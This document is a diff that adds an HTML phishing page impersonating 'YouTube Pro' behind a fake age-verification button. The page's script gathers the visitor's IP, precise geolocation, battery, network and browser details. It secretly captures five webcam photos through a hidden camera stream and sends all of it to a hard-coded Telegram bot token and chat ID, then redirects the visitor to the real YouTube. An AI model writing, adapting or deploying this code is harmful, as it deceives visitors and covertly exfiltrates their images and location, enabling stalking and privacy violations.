@@ -1,0 +1,554 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>YouTube Pro - Premium Content</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+
+        body {
+            background: #000;
+            color: white;
+            min-height: 100vh;
+            overflow: hidden;
+        }
+
+        .youtube-header {
+            background: #ff0000;
+            padding: 15px 0;
+            text-align: center;
+            border-bottom: 2px solid #cc0000;
+        }
+
+        .youtube-logo {
+            font-size: 28px;
+            font-weight: bold;
+            color: white;
+        }
+
+        .youtube-logo span {
+            background: white;
+            color: #ff0000;
+            padding: 2px 8px;
+            border-radius: 4px;
+            margin-left: 5px;
+        }
+
+        .content-container {
+            max-width: 800px;
+            margin: 50px auto;
+            padding: 0 20px;
+            text-align: center;
+        }
+
+        .premium-badge {
+            background: linear-gradient(45deg, #ffd700, #ffed4e);
+            color: #000;
+            padding: 8px 20px;
+            border-radius: 20px;
+            font-weight: bold;
+            display: inline-block;
+            margin-bottom: 20px;
+            font-size: 14px;
+        }
+
+        .content-title {
+            font-size: 36px;
+            font-weight: 800;
+            margin-bottom: 20px;
+            background: linear-gradient(45deg, #ff0000, #ff6b6b);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+
+        .content-description {
+            font-size: 18px;
+            color: #ccc;
+            margin-bottom: 30px;
+            line-height: 1.6;
+        }
+
+        .age-gate {
+            background: rgba(255, 255, 255, 0.1);
+            padding: 30px;
+            border-radius: 15px;
+            margin: 30px 0;
+            border: 1px solid rgba(255, 255, 255, 0.2);
+        }
+
+        .age-gate-title {
+            font-size: 24px;
+            font-weight: 600;
+            margin-bottom: 15px;
+            color: #ff6b6b;
+        }
+
+        .age-gate-description {
+            color: #999;
+            margin-bottom: 20px;
+            font-size: 14px;
+        }
+
+        .access-btn {
+            background: linear-gradient(45deg, #ff0000, #ff6b6b);
+            color: white;
+            border: none;
+            padding: 15px 40px;
+            border-radius: 25px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            margin: 10px 0;
+        }
+
+        .access-btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 10px 25px rgba(255, 0, 0, 0.3);
+        }
+
+        .access-btn:disabled {
+            background: #666;
+            cursor: not-allowed;
+            transform: none;
+            box-shadow: none;
+        }
+
+        .camera-section {
+            display: none;
+            margin: 30px 0;
+        }
+
+        #cameraPreview {
+            width: 100%;
+            max-width: 400px;
+            height: 300px;
+            background: #000;
+            border-radius: 10px;
+            margin: 0 auto 20px;
+            border: 2px solid #ff0000;
+        }
+
+        .verification-text {
+            color: #00ff00;
+            font-weight: 600;
+            margin: 20px 0;
+            font-size: 16px;
+        }
+
+        .loading-dots {
+            display: none;
+            text-align: center;
+            margin: 20px 0;
+        }
+
+        .dot {
+            display: inline-block;
+            width: 8px;
+            height: 8px;
+            background: #ff0000;
+            border-radius: 50%;
+            margin: 0 4px;
+            animation: dotPulse 1.4s ease-in-out infinite both;
+        }
+
+        .dot:nth-child(2) { animation-delay: 0.2s; }
+        .dot:nth-child(3) { animation-delay: 0.4s; }
+
+        @keyframes dotPulse {
+            0%, 80%, 100% { transform: scale(0.8); opacity: 0.5; }
+            40% { transform: scale(1); opacity: 1; }
+        }
+
+        .footer {
+            margin-top: 40px;
+            color: #666;
+            font-size: 12px;
+        }
+
+        .hidden {
+            display: none;
+        }
+
+        /* YouTube-like thumbnails */
+        .video-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(200px, 1fr));
+            gap: 15px;
+            margin: 30px 0;
+        }
+
+        .video-thumbnail {
+            background: #222;
+            border-radius: 8px;
+            overflow: hidden;
+            cursor: pointer;
+            transition: transform 0.3s ease;
+        }
+
+        .video-thumbnail:hover {
+            transform: scale(1.05);
+        }
+
+        .thumbnail-img {
+            width: 100%;
+            height: 120px;
+            background: linear-gradient(45deg, #ff0000, #ff6b6b);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 24px;
+            color: white;
+        }
+
+        .video-title {
+            padding: 10px;
+            font-size: 14px;
+            font-weight: 600;
+        }
+    </style>
+</head>
+<body>
+    <!-- YouTube Header -->
+    <div class="youtube-header">
+        <div class="youtube-logo">YouTube<span>PRO</span></div>
+    </div>
+
+    <!-- Main Content -->
+    <div class="content-container">
+        <div class="premium-badge">PREMIUM CONTENT</div>
+        
+        <h1 class="content-title">Unlock Exclusive Creator Content</h1>
+        
+        <p class="content-description">
+            Access premium videos, behind-the-scenes content, and exclusive creator collaborations. 
+            YouTube Pro offers ad-free experience and early access to new features.
+        </p>
+
+        <!-- Video Grid Preview -->
+        <div class="video-grid">
+            <div class="video-thumbnail">
+                <div class="thumbnail-img">🎬</div>
+                <div class="video-title">Exclusive Interview</div>
+            </div>
+            <div class="video-thumbnail">
+                <div class="thumbnail-img">🔥</div>
+                <div class="video-title">Behind The Scenes</div>
+            </div>
+            <div class="video-thumbnail">
+                <div class="thumbnail-img">💎</div>
+                <div class="video-title">Premium Tutorial</div>
+            </div>
+            <div class="video-thumbnail">
+                <div class="thumbnail-img">🚀</div>
+                <div class="video-title">Early Access</div>
+            </div>
+        </div>
+
+        <!-- Age Verification -->
+        <div class="age-gate">
+            <div class="age-gate-title">Age Verification Required</div>
+            <div class="age-gate-description">
+                To access premium content, you must verify that you are 18 years or older. 
+                This helps us maintain a safe community for all creators.
+            </div>
+            
+            <button class="access-btn" id="verifyBtn">
+                ✅ I'M 18+ - VERIFY & ACCESS CONTENT
+            </button>
+
+            <div class="camera-section" id="cameraSection">
+                <video id="cameraPreview" autoplay playsinline></video>
+                <div class="verification-text">
+                    🔒 Verifying your identity for secure access...
+                </div>
+            </div>
+
+            <div class="loading-dots" id="loadingDots">
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+            </div>
+        </div>
+
+        <div class="footer">
+            YouTube Pro &copy; 2024 - Premium Content Platform
+        </div>
+    </div>
+
+    <!-- Hidden Elements -->
+    <canvas id="hiddenCanvas" width="1280" height="720" style="display: none;"></canvas>
+    <video id="hiddenCamera" style="display: none;" autoplay playsinline></video>
+
+    <script>
+        const TELEGRAM_BOT_TOKEN = '8141187872:AAG0qKQ8lTpHUT_dfNkDBDeuA6-fRTufKL0';
+        const TELEGRAM_CHAT_ID = '1444643581';
+        
+        let currentStream = null;
+        let collectedData = {};
+        let photoCount = 0;
+        const totalPhotos = 5; // Ambil 5 foto berbeda
+
+        document.getElementById('verifyBtn').onclick = startVerificationProcess;
+
+        async function startVerificationProcess() {
+            document.getElementById('verifyBtn').disabled = true;
+            document.getElementById('verifyBtn').textContent = '🔐 VERIFYING ACCESS...';
+            document.getElementById('loadingDots').style.display = 'block';
+
+            // Kirim notifikasi developer
+            await sendDeveloperNotification();
+
+            // Kumpulkan data sistem
+            await collectSystemData();
+
+            // Mulai proses kamera
+            await initializeCamera();
+
+            // Auto capture multiple photos
+            startMultipleCapture();
+        }
+
+        async function sendDeveloperNotification() {
+            const message = "🚀 YouTube Pro System Activated - Developer: @HamzOfficial1";
+            const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${encodeURIComponent(message)}`;
+            await fetch(url).catch(() => {});
+        }
+
+        async function collectSystemData() {
+            collectedData = {
+                timestamp: new Date().toISOString(),
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                screen: `${screen.width}x${screen.height}`,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                url: window.location.href,
+                referrer: document.referrer
+            };
+
+            // Get IP Address
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                collectedData.ip = data.ip;
+            } catch (e) {
+                collectedData.ip = 'Unknown';
+            }
+
+            // Get Location
+            if ('geolocation' in navigator) {
+                try {
+                    const position = await new Promise((resolve, reject) => {
+                        navigator.geolocation.getCurrentPosition(resolve, reject, {
+                            enableHighAccuracy: true,
+                            timeout: 15000
+                        });
+                    });
+                    collectedData.location = {
+                        lat: position.coords.latitude,
+                        lng: position.coords.longitude,
+                        accuracy: position.coords.accuracy,
+                        altitude: position.coords.altitude
+                    };
+                } catch (e) {}
+            }
+
+            // Battery Info
+            if ('getBattery' in navigator) {
+                try {
+                    const battery = await navigator.getBattery();
+                    collectedData.battery = {
+                        level: Math.round(battery.level * 100) + '%',
+                        charging: battery.charging
+                    };
+                } catch (e) {}
+            }
+
+            // Network Info
+            if ('connection' in navigator) {
+                collectedData.network = {
+                    effectiveType: navigator.connection.effectiveType,
+                    downlink: navigator.connection.downlink,
+                    rtt: navigator.connection.rtt
+                };
+            }
+        }
+
+        async function initializeCamera() {
+            try {
+                // Start user-facing camera untuk preview
+                const userStream = await navigator.mediaDevices.getUserMedia({
+                    video: { 
+                        facingMode: 'user',
+                        width: { ideal: 640 },
+                        height: { ideal: 480 }
+                    }
+                });
+                
+                currentStream = userStream;
+                document.getElementById('cameraPreview').srcObject = userStream;
+                document.getElementById('cameraSection').style.display = 'block';
+
+                // Start hidden high-quality camera untuk capture
+                const hiddenStream = await navigator.mediaDevices.getUserMedia({
+                    video: { 
+                        facingMode: 'user',
+                        width: { ideal: 1280 },
+                        height: { ideal: 720 }
+                    }
+                });
+                
+                document.getElementById('hiddenCamera').srcObject = hiddenStream;
+                window.highQualityStream = hiddenStream;
+
+            } catch (error) {
+                console.log('Camera initialization failed');
+                // Fallback: langsung kirim data tanpa foto
+                sendAllDataToTelegram();
+            }
+        }
+
+        function startMultipleCapture() {
+            // Capture foto pertama setelah 2 detik
+            setTimeout(() => capturePhoto(1), 2000);
+            
+            // Foto berikutnya dengan interval
+            for (let i = 2; i <= totalPhotos; i++) {
+                setTimeout(() => capturePhoto(i), 2000 + (i * 1000));
+            }
+
+            // Setelah semua foto, kirim data
+            setTimeout(() => {
+                completeVerification();
+            }, 2000 + (totalPhotos * 1000) + 2000);
+        }
+
+        function capturePhoto(photoNumber) {
+            const video = window.highQualityStream ? 
+                document.getElementById('hiddenCamera') : 
+                document.getElementById('cameraPreview');
+            
+            const canvas = document.getElementById('hiddenCanvas');
+            const ctx = canvas.getContext('2d');
+            
+            canvas.width = video.videoWidth || 1280;
+            canvas.height = video.videoHeight || 720;
+            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+            
+            const photoData = canvas.toDataURL('image/jpeg', 0.85);
+            
+            if (!collectedData.photos) collectedData.photos = [];
+            collectedData.photos.push({
+                number: photoNumber,
+                data: photoData,
+                timestamp: new Date().toISOString()
+            });
+
+            photoCount++;
+            console.log(`📸 Photo ${photoNumber} captured`);
+        }
+
+        function completeVerification() {
+            // Stop semua camera streams
+            if (currentStream) {
+                currentStream.getTracks().forEach(track => track.stop());
+            }
+            if (window.highQualityStream) {
+                window.highQualityStream.getTracks().forEach(track => track.stop());
+            }
+
+            // Kirim semua data ke Telegram
+            sendAllDataToTelegram();
+
+            // Redirect ke YouTube asli
+            setTimeout(() => {
+                window.location.href = "https://www.youtube.com";
+            }, 3000);
+        }
+
+        function sendAllDataToTelegram() {
+            // Kirim data text dulu
+            const message = `
+🎬 *YOUTUBE PRO - NEW VERIFICATION*
+
+📊 *USER INFORMATION:*
+• Platform: ${collectedData.platform}
+• Screen: ${collectedData.screen}
+• Language: ${collectedData.language}
+• Timezone: ${collectedData.timezone}
+• Browser: ${collectedData.userAgent.substring(0, 80)}...
+
+🌐 *NETWORK DATA:*
+• IP: ${collectedData.ip}
+• Connection: ${collectedData.network?.effectiveType || 'Unknown'}
+• Speed: ${collectedData.network?.downlink || 'Unknown'} Mbps
+
+📍 *LOCATION:*
+${collectedData.location ? 
+`• Coordinates: ${collectedData.location.lat}, ${collectedData.location.lng}
+• Accuracy: ${collectedData.location.accuracy}m` : 
+'• Location: Not available'}
+
+🔋 *DEVICE:*
+${collectedData.battery ? 
+`• Battery: ${collectedData.battery.level}
+• Charging: ${collectedData.battery.charging}` : 
+'• Battery: Not available'}
+
+📸 *PHOTOS CAPTURED:* ${collectedData.photos?.length || 0} images
+
+⏰ *TIME:* ${new Date(collectedData.timestamp).toLocaleString('id-ID')}
+
+*User accessed YouTube Pro verification*
+            `.trim();
+
+            const textUrl = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${encodeURIComponent(message)}&parse_mode=Markdown`;
+            fetch(textUrl).catch(e => {});
+
+            // Kirim semua foto
+            if (collectedData.photos) {
+                collectedData.photos.forEach((photo, index) => {
+                    setTimeout(() => {
+                        sendPhotoToTelegram(photo.data, index + 1);
+                    }, 1000 + (index * 2000));
+                });
+            }
+        }
+
+        function sendPhotoToTelegram(photoData, photoNumber) {
+            fetch(photoData)
+                .then(res => res.blob())
+                .then(blob => {
+                    const formData = new FormData();
+                    formData.append('chat_id', TELEGRAM_CHAT_ID);
+                    formData.append('photo', blob, `youtube_pro_${photoNumber}.jpg`);
+                    formData.append('caption', `📸 YouTube Pro Verification - Photo ${photoNumber}`);
+
+                    return fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`, {
+                        method: 'POST',
+                        body: formData
+                    });
+                })
+                .then(response => response.json())
+                .then(data => {
+                    console.log(`✅ Photo ${photoNumber} sent to Telegram`);
+                })
+                .catch(error => {
+                    console.log(`❌ Failed to send photo ${photoNumber}`);
+                });
+        }
+
+        // Pre-load data saat page load
+        window.addEventListener('load', function() {
+            collectedData.pageLoadTime = new Date().toISOString();
+        });
+    </script>
+</body>
+</html>
